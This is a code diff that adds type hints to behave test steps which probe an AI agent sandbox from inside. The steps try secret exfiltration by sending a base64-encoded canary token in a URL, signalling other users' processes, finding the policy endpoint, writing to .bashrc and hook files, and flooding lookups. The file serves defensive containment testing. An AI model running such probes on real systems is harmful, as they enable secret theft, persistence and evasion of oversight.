@@ -1,11 +1,15 @@
-"""Steps for the checks that came from the former fixed agent-level suite (@suite.fixed):
-ICMP, encoded placeholders, what the sandbox can see and write, audit volume, rule proposals."""
+"""Steps for the checks that came from the former fixed agent-level suite (@suite.fixed).
+
+ICMP, encoded placeholders, what the sandbox can see and write, audit volume, rule proposals.
+"""
 
 import base64
 import re
 import sys
 import time
 from pathlib import Path
+
+from behave.runner import Context
 
 from behave import given, then, when
 
@@ -26,14 +30,14 @@ PERSIST_TARGETS = ["/sandbox/.bashrc", "/sandbox/.profile", "/opt/data/hooks/x",
 # ---- ICMP -------------------------------------------------------------------------------
 
 @when('the sandbox pings "{host:Q}"')
-def step_ping(context, host):
+def step_ping(context: Context, host: str) -> None:
     context.obs = probes.found(f"ping -c1 -W3 {sq(host)} 2>&1 | tail -2", r" 0% packet loss", host, "ping")
 
 
 # ---- Encoded placeholder ----------------------------------------------------------------
 
 @when("the sandbox sends the canary placeholder to the echo server base64-encoded in the URL")
-def step_b64_placeholder(context):
+def step_b64_placeholder(context: Context) -> None:
     url = f"http://{HOSTI}:9901/{context.hex}-b64?t="
     context.obs = probes.command(
         f'curl -sS -m {TIMEOUT} -o /dev/null -w "HTTP %{{http_code}}" "{url}$(printf %s "$CANARY_TOKEN" | base64 -w0)"',
@@ -41,7 +45,7 @@ def step_b64_placeholder(context):
 
 
 @then("the echo server receives the encoded placeholder, not the real secret")
-def step_b64_received(context):
+def step_b64_received(context: Context) -> None:
     context.expect = "allowed"
     lines = []
     for _ in range(5):                      # the echo server may flush a moment later
@@ -60,30 +64,30 @@ def step_b64_received(context):
 # ---- What the sandbox can see and change ------------------------------------------------
 
 @when("the sandbox lists the processes of other users")
-def step_list_foreign(context):
+def step_list_foreign(context: Context) -> None:
     context.obs = probes.found("ps -eo uid=,pid=,comm= | awk -v me=\"$(id -u)\" '$1!=me' | head -5",
                                r"^\s*\d+\s+\d+\s+\S+")
 
 
 @then("none are visible")
-def step_none_visible(context):
+def step_none_visible(context: Context) -> None:
     blocked(context, "no other user's process to be visible", "processes of other users are visible")
 
 
 @when("the sandbox tries to signal each process of another user")
-def step_signal_foreign(context):
+def step_signal_foreign(context: Context) -> None:
     context.obs = probes.found(
         "me=$(id -u); for p in $(ps -eo uid=,pid= | awk -v me=\"$me\" '$1!=me{print $2}'); do "
         "kill -0 \"$p\" 2>/dev/null && echo \"SIGNALABLE $p\"; done; echo checked", r"^SIGNALABLE \d+")
 
 
 @then("it can signal none of them")
-def step_signal_none(context):
+def step_signal_none(context: Context) -> None:
     blocked(context, "no process of another user to be signalable", "it could signal one")
 
 
 @when("the sandbox looks for signs that it runs in OpenShell")
-def step_discovery(context):
+def step_discovery(context: Context) -> None:
     context.obs = probes.found(
         "getent hosts policy.local; env | grep -E '^(OPENSHELL|SSL_CERT_FILE)' | cut -d= -f1; "
         "curl -sS -m 8 -o /dev/null -w 'http://policy.local/ answers HTTP %{http_code}' http://policy.local/ 2>&1",
@@ -91,12 +95,12 @@ def step_discovery(context):
 
 
 @then("it finds the policy endpoint")
-def step_discovery_found(context):
+def step_discovery_found(context: Context) -> None:
     allowed(context, "policy.local to stay hidden", "it finds policy.local")
 
 
 @when("the sandbox tries to create a file in each place that runs code later")
-def step_persist(context):
+def step_persist(context: Context) -> None:
     mark = f".{context.hex}"
     loop = " ".join(sq(p) for p in PERSIST_TARGETS)
     context.obs = probes.found(
@@ -108,14 +112,14 @@ def step_persist(context):
 
 
 @then("it can write to at least one of them")
-def step_persist_some(context):
+def step_persist_some(context: Context) -> None:
     allowed(context, "every one of them to be read-only", "it can write to at least one")
 
 
 # ---- Audit volume -----------------------------------------------------------------------
 
 @when('the sandbox looks up {n:d} made-up names under "{domain:Q}" at once')
-def step_flood(context, n, domain):
+def step_flood(context: Context, n: int, domain: str) -> None:
     names = f"https://f{{}}-{context.hex}.{domain}/"
     r = sbx.run(f"seq {n} | xargs -P 20 -I{{}} curl -s -m 5 -o /dev/null {sq(names)}; echo sent",
                 timeout=TIMEOUT + 120)
@@ -124,10 +128,11 @@ def step_flood(context, n, domain):
 
 
 @then("the audit log records a denial for each of the {n:d} names")
-def step_flood_logged(context, n):
+def step_flood_logged(context: Context, n: int) -> None:
     _, rx = context.flood
     context.expect = BLOCKED
-    seen, deadline = set(), time.time() + 20
+    seen: set[str] = set()
+    deadline = time.time() + 20
     while len(seen) < n and time.time() < deadline:
         seen = {m.group(1) for l in ocsf.lines_since(context.t0) if " DENIED " in l for m in rx.finditer(l)}
         if len(seen) < n:
@@ -141,18 +146,18 @@ def step_flood_logged(context, n):
 # ---- Rule proposals ---------------------------------------------------------------------
 
 def _rule_history() -> tuple[int, int]:
-    """(proposed, approved) entries in the sandbox's rule history."""
+    """Count the (proposed, approved) entries in the sandbox's rule history."""
     text = sbx.host(["openshell", "rule", "history", sbx.SANDBOX]).out
     return (len(re.findall(r"\bproposed\b", text)), len(re.findall(r"\bapproved\b", text, re.I)))
 
 
 @given("I note the sandbox's rule history")
-def step_note_rules(context):
+def step_note_rules(context: Context) -> None:
     context.rules_before = _rule_history()
 
 
 @then("no new rule has been approved")
-def step_no_approval(context):
+def step_no_approval(context: Context) -> None:
     (p0, a0), deadline = context.rules_before, time.time() + 6
     while True:                             # proposals are generated a moment after the denial
         p1, a1 = _rule_history()
